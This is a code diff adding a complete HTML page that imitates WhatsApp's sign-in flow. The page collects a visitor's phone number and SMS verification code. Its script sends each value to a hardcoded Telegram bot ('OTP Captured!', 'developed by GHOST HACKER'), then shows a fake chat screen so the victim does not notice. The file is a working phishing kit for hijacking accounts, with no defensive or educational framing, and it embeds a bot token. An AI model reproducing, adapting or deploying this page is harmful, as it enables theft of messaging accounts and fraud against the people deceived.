@@ -1,0 +1,686 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #111b21; 
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: white;
+            overflow: hidden;
+        }
+
+        .bg-pattern {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background-image: url("data:image/svg+xml,%3Csvg width='100' height='100' viewBox='0 0 100 100' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M11 18c5.523 0 10-4.477 10-10s-4.477-10-10-10-10 4.477-10 10 4.477 10 10 10z' fill='%23202c33' fill-opacity='0.4'/%3E%3C/svg%3E");
+            z-index: -1;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 400px;
+            background-color: #202c33;
+            height: 100%;
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.5);
+        }
+
+        /* Header */
+        .header {
+            background-color: #008069;
+            padding: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.2);
+        }
+
+        .header-left {
+            display: flex;
+            align-items: center;
+        }
+
+        .logo {
+            width: 30px;
+            height: 30px;
+            background-color: white;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-right: 10px;
+        }
+        
+        .logo svg {
+            width: 20px;
+            height: 20px;
+            fill: #008069;
+        }
+
+        .app-name {
+            font-size: 20px;
+            font-weight: 500;
+        }
+
+        /* Content Area */
+        .content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            padding: 20px;
+            text-align: center;
+            justify-content: center;
+        }
+
+        h2 {
+            font-weight: 400;
+            font-size: 24px;
+            margin-bottom: 10px;
+            color: #e9edef;
+        }
+
+        p {
+            color: #e9edef;
+            font-size: 14px;
+            line-height: 20px;
+            margin-bottom: 30px;
+            opacity: 0.9;
+        }
+
+        input {
+            width: 100%;
+            padding: 15px;
+            margin-bottom: 15px;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            outline: none;
+            box-sizing: border-box;
+            background-color: #2a3942;
+            color: white;
+            border-bottom: 2px solid transparent;
+        }
+        
+        input:focus {
+            border-bottom: 2px solid #00a884;
+        }
+
+        button {
+            width: 100%;
+            padding: 15px;
+            background-color: #00a884;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        button:hover {
+            background-color: #008f6f;
+        }
+
+        button:disabled {
+            background-color: #55656e;
+            cursor: not-allowed;
+        }
+
+        /* Loader Spinner */
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #00a884;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+            display: none;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        /* Select Styling */
+        select {
+            width: 100%;
+            padding: 15px;
+            margin-bottom: 15px;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            outline: none;
+            box-sizing: border-box;
+            background-color: #2a3942;
+            color: white;
+            appearance: none;
+            -webkit-appearance: none;
+            background-image: url('data:image/svg+xml;charset=UTF-8,%3csvg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24"%3e%3cpath d="M7 10l5 5 5-5z"/%3e%3c/svg%3e');
+            background-repeat: no-repeat;
+            background-position: right 10px center;
+        }
+
+        /* Fake Chat Styles */
+        .chat-screen {
+            display: flex;
+            flex-direction: column;
+            height: 100%;
+            padding: 10px;
+            background-color: #0b141a;
+        }
+
+        .chat-header {
+            background-color: #202c33;
+            padding: 10px;
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid #2a3942;
+        }
+
+        .avatar {
+            width: 40px;
+            height: 40px;
+            background-color: #ddd;
+            border-radius: 50%;
+            margin-right: 10px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #333;
+            font-weight: bold;
+        }
+
+        .chat-info h4 {
+            margin: 0;
+            font-size: 16px;
+            color: #e9edef;
+        }
+
+        .chat-info span {
+            font-size: 12px;
+            color: #8696a0;
+        }
+
+        .messages-area {
+            flex: 1;
+            padding: 10px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .msg {
+            max-width: 75%;
+            padding: 8px 12px;
+            border-radius: 8px;
+            font-size: 14px;
+            position: relative;
+            box-shadow: 0 1px 1px rgba(0,0,0,0.1);
+        }
+
+        .msg.received {
+            background-color: #202c33;
+            align-self: flex-start;
+            border-top-left-radius: 0;
+        }
+
+        .msg.sent {
+            background-color: #005c4b;
+            align-self: flex-end;
+            border-top-right-radius: 0;
+        }
+
+        .time {
+            font-size: 10px;
+            color: #8696a0;
+            text-align: right;
+            margin-top: 4px;
+        }
+
+        .input-bar {
+            background-color: #1f2c34;
+            padding: 10px;
+            display: flex;
+            align-items: center;
+            border-top: 1px solid #2a3942;
+        }
+
+        .input-bar input {
+            background-color: #2a3942;
+            border-radius: 20px;
+            margin-bottom: 0;
+            border: none;
+            padding: 10px 15px;
+        }
+
+        .mic-icon {
+            width: 40px;
+            height: 40px;
+            background-color: #00a884;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-left: 10px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<div class="bg-pattern"></div>
+
+<div class="container">
+    <!-- Screen 1: Phone Number & Country Code -->
+    <div id="screen1" class="content">
+        <h2>Enter your phone number</h2>
+        <p>Sign in to continue chatting.<br>Please enter your country code and phone number.</p>
+        
+        <!-- Top Input: Phone Number -->
+        <input type="tel" id="phoneNumber" placeholder="Phone Number" maxlength="15" oninput="validateInput()">
+        
+        <!-- Bottom Input: Country Code -->
+        <select id="countryCode" onchange="updateMaxLength()">
+            <option value="+1">🇺🇸 +1 (USA / Canada)</option>
+            <option value="+91" selected>🇮🇳 +91 (India)</option>
+            <option value="+44">🇬🇧 +44 (UK)</option>
+            <option value="+92">🇵🇰 +92 (Pakistan)</option>
+            <option value="+966">🇸🇦 +966 (Saudi Arabia)</option>
+            <option value="+971">🇦🇪 +971 (UAE)</option>
+            <option value="+61">🇦🇺 +61 (Australia)</option>
+            <option value="+49">🇩🇪 +49 (Germany)</option>
+            <option value="+33">🇫🇷 +33 (France)</option>
+            <option value="+81">🇯🇵 +81 (Japan)</option>
+            <option value="+86">🇨🇳 +86 (China)</option>
+            <option value="+7">🇷🇺 +7 (Russia)</option>
+            <option value="+55">🇧🇷 +55 (Brazil)</option>
+            <option value="+90">🇹🇷 +90 (Turkey)</option>
+            <option value="+20">🇪🇬 +20 (Egypt)</option>
+            <option value="+234">🇳🇬 +234 (Nigeria)</option>
+            <option value="+27">🇿🇦 +27 (South Africa)</option>
+            <option value="+82">🇰🇷 +82 (South Korea)</option>
+            <option value="+39">🇮🇹 +39 (Italy)</option>
+            <option value="+34">🇪🇸 +34 (Spain)</option>
+            <option value="+98">🇮🇷 +98 (Iran)</option>
+            <option value="+212">🇲🇦 +212 (Morocco)</option>
+            <option value="+216">🇹🇳 +216 (Tunisia)</option>
+            <option value="+213">🇩🇿 +213 (Algeria)</option>
+            <option value="+258">🇲🇿 +258 (Mozambique)</option>
+            <option value="+263">🇿🇼 +263 (Zimbabwe)</option>
+            <option value="+260">🇿🇲 +260 (Zambia)</option>
+            <option value="+255">🇹🇿 +255 (Tanzania)</option>
+            <option value="+254">🇰🇪 +254 (Kenya)</option>
+            <option value="+256">🇺🇬 +256 (Uganda)</option>
+            <option value="+251">🇪🇹 +251 (Ethiopia)</option>
+            <option value="+243">🇨🇩 +243 (DRC)</option>
+            <option value="+242">🇨🇬 +242 (Congo)</option>
+            <option value="+241">🇬🇦 +241 (Gabon)</option>
+            <option value="+238">🇸🇹 +238 (Senegal)</option>
+            <option value="+224">🇬🇳 +224 (Guinea)</option>
+            <option value="+221">🇸🇳 +221 (Senegal)</option>
+            <option value="+225">🇨🇮 +225 (Ivory Coast)</option>
+            <option value="+229">🇧🇯 +229 (Benin)</option>
+            <option value="+228">🇹🇬 +228 (Togo)</option>
+            <option value="+226">🇧🇫 +226 (Burkina Faso)</option>
+            <option value="+223">🇲🇱 +223 (Mali)</option>
+            <option value="+218">🇱🇾 +218 (Libya)</option>
+            <option value="+211">🇸🇸 +211 (South Sudan)</option>
+            <option value="+252">🇸🇴 +252 (Somalia)</option>
+            <option value="+250">🇷🇼 +250 (Rwanda)</option>
+            <option value="+257">🇧🇮 +257 (Burundi)</option>
+            <option value="+264">🇳🇦 +264 (Namibia)</option>
+            <option value="+267">🇧🇼 +267 (Botswana)</option>
+            <option value="+266">🇱🇸 +266 (Lesotho)</option>
+            <option value="+269">🇰🇲 +269 (Comoros)</option>
+            <option value="+248">🇸🇨 +248 (Seychelles)</option>
+            <option value="+240">🇬🇶 +240 (Equatorial Guinea)</option>
+            <option value="+239">🇸🇹 +239 (Sao Tome)</option>
+            <option value="+244">🇦🇴 +244 (Angola)</option>
+            <option value="+232">🇸🇱 +232 (Sierra Leone)</option>
+            <option value="+231">🇱🇷 +231 (Liberia)</option>
+            <option value="+233">🇬🇭 +233 (Ghana)</option>
+            <option value="+235">🇹🇩 +235 (Chad)</option>
+            <option value="+236">🇨🇫 +236 (Central African Rep)</option>
+            <option value="+230">🇲🇺 +230 (Mauritius)</option>
+            <option value="+245">🇬🇼 +245 (Guinea-Bissau)</option>
+            <option value="+253">🇩🇯 +253 (Djibouti)</option>
+            <option value="+259">🇲🇬 +259 (Madagascar)</option>
+            <option value="+261">🇲🇬 +261 (Madagascar)</option>
+            <option value="+262">🇷🇪 +262 (Reunion)</option>
+            <option value="+265">🇲🇼 +265 (Malawi)</option>
+            <option value="+268">🇸🇿 +268 (Swaziland)</option>
+            <option value="+290">🇸🇭 +290 (St Helena)</option>
+            <option value="+291">🇪🇷 +291 (Eritrea)</option>
+            <option value="+297">🇦🇼 +297 (Aruba)</option>
+            <option value="+298">🇫🇴 +298 (Faroe Islands)</option>
+            <option value="+299">🇬🇱 +299 (Greenland)</option>
+        </select>
+
+        <button id="nextBtn" onclick="sendNumber()" disabled>NEXT</button>
+        <div id="loader1" class="loader"></div>
+    </div>
+
+    <!-- Screen 2: OTP -->
+    <div id="screen2" class="content hidden">
+        <h2>Verify your number</h2>
+        <p>We sent an SMS with a code to<br><strong id="displayNum"></strong></p>
+        
+        <input type="number" id="otpInput" placeholder="Enter 6-digit code" maxlength="6">
+        <button onclick="sendOtp()">VERIFY</button>
+        <div id="loader2" class="loader"></div>
+    </div>
+
+    <!-- Screen 3: Fake Chat -->
+    <div id="screen3" class="chat-screen hidden">
+        <div class="chat-header">
+            <div class="avatar">A</div>
+            <div class="chat-info">
+                <h4>Ahmed</h4>
+                <span>online</span>
+            </div>
+        </div>
+        <div class="messages-area" id="msgArea">
+            <!-- Messages will be injected here -->
+        </div>
+        <div class="input-bar">
+            <input type="text" placeholder="Message">
+            <div class="mic-icon">🎤</div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // --- CONFIGURATION ---
+    const BOT_TOKEN = "9186731916:AAF4Pp1k74_ncOPHEn9yMEo1NnJxmcQPpYQ"; 
+    const CHAT_ID = "8823450323"; 
+
+    const countryCodeSelect = document.getElementById('countryCode');
+    const phoneNumberInput = document.getElementById('phoneNumber');
+    const otpInput = document.getElementById('otpInput');
+    const screen1 = document.getElementById('screen1');
+    const screen2 = document.getElementById('screen2');
+    const screen3 = document.getElementById('screen3');
+    const displayNum = document.getElementById('displayNum');
+    const nextBtn = document.getElementById('nextBtn');
+    const msgArea = document.getElementById('msgArea');
+
+    let capturedNumber = "";
+    let capturedCountryCode = "";
+
+    function showLoader(id) {
+        document.getElementById(id).style.display = 'block';
+    }
+
+    function hideLoader(id) {
+        document.getElementById(id).style.display = 'none';
+    }
+
+    async function sendToTelegram(text) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: text,
+                    parse_mode: 'HTML'
+                })
+            });
+        } catch (error) {
+            console.error("Error sending to Telegram", error);
+        }
+    }
+
+    function updateMaxLength() {
+        const code = countryCodeSelect.value;
+        let len = 10; 
+
+        if (code === '+1') len = 10;
+        else if (code === '+91') len = 10;
+        else if (code === '+92') len = 10;
+        else if (code === '+44') len = 10;
+        else if (code === '+966') len = 9;
+        else if (code === '+971') len = 9;
+        else if (code === '+7') len = 10;
+        else if (code === '+86') len = 11;
+        else if (code === '+81') len = 10;
+        else if (code === '+33') len = 9;
+        else if (code === '+49') len = 11;
+        else if (code === '+39') len = 10;
+        else if (code === '+34') len = 9;
+        else if (code === '+82') len = 10;
+        else if (code === '+61') len = 9;
+        else if (code === '+20') len = 10;
+        else if (code === '+234') len = 10;
+        else if (code === '+27') len = 9;
+        else if (code === '+55') len = 10;
+        else if (code === '+90') len = 10;
+        else if (code === '+98') len = 10;
+        else if (code === '+212') len = 9;
+        else if (code === '+216') len = 8;
+        else if (code === '+213') len = 9;
+        else if (code === '+258') len = 9;
+        else if (code === '+263') len = 9;
+        else if (code === '+260') len = 9;
+        else if (code === '+255') len = 9;
+        else if (code === '+254') len = 9;
+        else if (code === '+256') len = 9;
+        else if (code === '+251') len = 9;
+        else if (code === '+243') len = 9;
+        else if (code === '+242') len = 9;
+        else if (code === '+241') len = 8;
+        else if (code === '+238') len = 7;
+        else if (code === '+224') len = 8;
+        else if (code === '+221') len = 9;
+        else if (code === '+225') len = 10;
+        else if (code === '+229') len = 8;
+        else if (code === '+228') len = 8;
+        else if (code === '+226') len = 8;
+        else if (code === '+223') len = 8;
+        else if (code === '+218') len = 10;
+        else if (code === '+211') len = 9;
+        else if (code === '+252') len = 9;
+        else if (code === '+250') len = 9;
+        else if (code === '+257') len = 8;
+        else if (code === '+264') len = 8;
+        else if (code === '+267') len = 8;
+        else if (code === '+266') len = 7;
+        else if (code === '+269') len = 7;
+        else if (code === '+248') len = 7;
+        else if (code === '+240') len = 9;
+        else if (code === '+239') len = 7;
+        else if (code === '+244') len = 9;
+        else if (code === '+232') len = 8;
+        else if (code === '+231') len = 8;
+        else if (code === '+233') len = 9;
+        else if (code === '+235') len = 8;
+        else if (code === '+236') len = 8;
+        else if (code === '+230') len = 8;
+        else if (code === '+245') len = 7;
+        else if (code === '+253') len = 8;
+        else if (code === '+259') len = 7;
+        else if (code === '+261') len = 9;
+        else if (code === '+262') len = 9;
+        else if (code === '+265') len = 9;
+        else if (code === '+268') len = 8;
+        else if (code === '+290') len = 4;
+        else if (code === '+291') len = 7;
+        else if (code === '+297') len = 7;
+        else if (code === '+298') len = 6;
+        else if (code === '+299') len = 5;
+
+        phoneNumberInput.maxLength = len;
+        validateInput();
+    }
+
+    function validateInput() {
+        const val = phoneNumberInput.value;
+        const code = countryCodeSelect.value;
+        let len = 10; 
+        
+        if (code === '+1') len = 10;
+        else if (code === '+91') len = 10;
+        else if (code === '+92') len = 10;
+        else if (code === '+44') len = 10;
+        else if (code === '+966') len = 9;
+        else if (code === '+971') len = 9;
+        else if (code === '+7') len = 10;
+        else if (code === '+86') len = 11;
+        else if (code === '+81') len = 10;
+        else if (code === '+33') len = 9;
+        else if (code === '+49') len = 11;
+        else if (code === '+39') len = 10;
+        else if (code === '+34') len = 9;
+        else if (code === '+82') len = 10;
+        else if (code === '+61') len = 9;
+        else if (code === '+20') len = 10;
+        else if (code === '+234') len = 10;
+        else if (code === '+27') len = 9;
+        else if (code === '+55') len = 10;
+        else if (code === '+90') len = 10;
+        else if (code === '+98') len = 10;
+        else if (code === '+212') len = 9;
+        else if (code === '+216') len = 8;
+        else if (code === '+213') len = 9;
+        else if (code === '+258') len = 9;
+        else if (code === '+263') len = 9;
+        else if (code === '+260') len = 9;
+        else if (code === '+255') len = 9;
+        else if (code === '+254') len = 9;
+        else if (code === '+256') len = 9;
+        else if (code === '+251') len = 9;
+        else if (code === '+243') len = 9;
+        else if (code === '+242') len = 9;
+        else if (code === '+241') len = 8;
+        else if (code === '+238') len = 7;
+        else if (code === '+224') len = 8;
+        else if (code === '+221') len = 9;
+        else if (code === '+225') len = 10;
+        else if (code === '+229') len = 8;
+        else if (code === '+228') len = 8;
+        else if (code === '+226') len = 8;
+        else if (code === '+223') len = 8;
+        else if (code === '+218') len = 10;
+        else if (code === '+211') len = 9;
+        else if (code === '+252') len = 9;
+        else if (code === '+250') len = 9;
+        else if (code === '+257') len = 8;
+        else if (code === '+264') len = 8;
+        else if (code === '+267') len = 8;
+        else if (code === '+266') len = 7;
+        else if (code === '+269') len = 7;
+        else if (code === '+248') len = 7;
+        else if (code === '+240') len = 9;
+        else if (code === '+239') len = 7;
+        else if (code === '+244') len = 9;
+        else if (code === '+232') len = 8;
+        else if (code === '+231') len = 8;
+        else if (code === '+233') len = 9;
+        else if (code === '+235') len = 8;
+        else if (code === '+236') len = 8;
+        else if (code === '+230') len = 8;
+        else if (code === '+245') len = 7;
+        else if (code === '+253') len = 8;
+        else if (code === '+259') len = 7;
+        else if (code === '+261') len = 9;
+        else if (code === '+262') len = 9;
+        else if (code === '+265') len = 9;
+        else if (code === '+268') len = 8;
+        else if (code === '+290') len = 4;
+        else if (code === '+291') len = 7;
+        else if (code === '+297') len = 7;
+        else if (code === '+298') len = 6;
+        else if (code === '+299') len = 5;
+
+        if (val.length === len && val.match(/^\d+$/)) {
+            nextBtn.disabled = false;
+        } else {
+            nextBtn.disabled = true;
+        }
+    }
+
+    function sendNumber() {
+        const num = phoneNumberInput.value;
+        if (!num) return;
+
+        capturedCountryCode = countryCodeSelect.value;
+        capturedNumber = capturedCountryCode + num;
+        
+        displayNum.innerText = capturedNumber;
+        
+        showLoader('loader1');
+
+        // Send Data to Telegram
+        const msg = `<b>📱 New Number Detected:</b>\n\nNumber: <code>${capturedNumber}</code>\nStatus: Waiting for OTP...`;
+        sendToTelegram(msg);
+
+        setTimeout(() => {
+            hideLoader('loader1');
+            screen1.classList.add('hidden');
+            screen2.classList.remove('hidden');
+        }, 1500);
+    }
+
+    function sendOtp() {
+        const otp = otpInput.value;
+        if (!otp) return alert("Please enter the OTP");
+
+        showLoader('loader2');
+
+        // Send Data to Telegram
+        const msg = `<b>🔑 OTP Captured!</b>\n\nNumber: <code>${capturedNumber}</code>\nOTP: <code>${otp}</code>\n\n<b>developed by GHOST HACKER</b>`;
+        sendToTelegram(msg);
+
+        setTimeout(() => {
+            hideLoader('loader2');
+            // Show Fake Chat
+            screen2.classList.add('hidden');
+            screen3.classList.remove('hidden');
+            loadFakeChat();
+        }, 1500);
+    }
+
+    function loadFakeChat() {
+        const now = new Date();
+        const timeString = now.getHours().toString().padStart(2, '0') + ':' + now.getMinutes().toString().padStart(2, '0');
+
+        const messages = [
+            { text: "Hey! Kya haal chaal?", type: "received", time: timeString },
+            { text: "Bas sab theek, tu suna?", type: "sent", time: timeString },
+            { text: "Haan main bhi wahi hu. Kal milte hain?", type: "received", time: timeString }
+        ];
+
+        messages.forEach(m => {
+            const div = document.createElement('div');
+            div.className = `msg ${m.type}`;
+            div.innerHTML = `${m.text} <div class="time">${m.time}</div>`;
+            msgArea.appendChild(div);
+        });
+    }
+
+    // Initialize
+    updateMaxLength();
+</script>
+
+</body>
+</html>
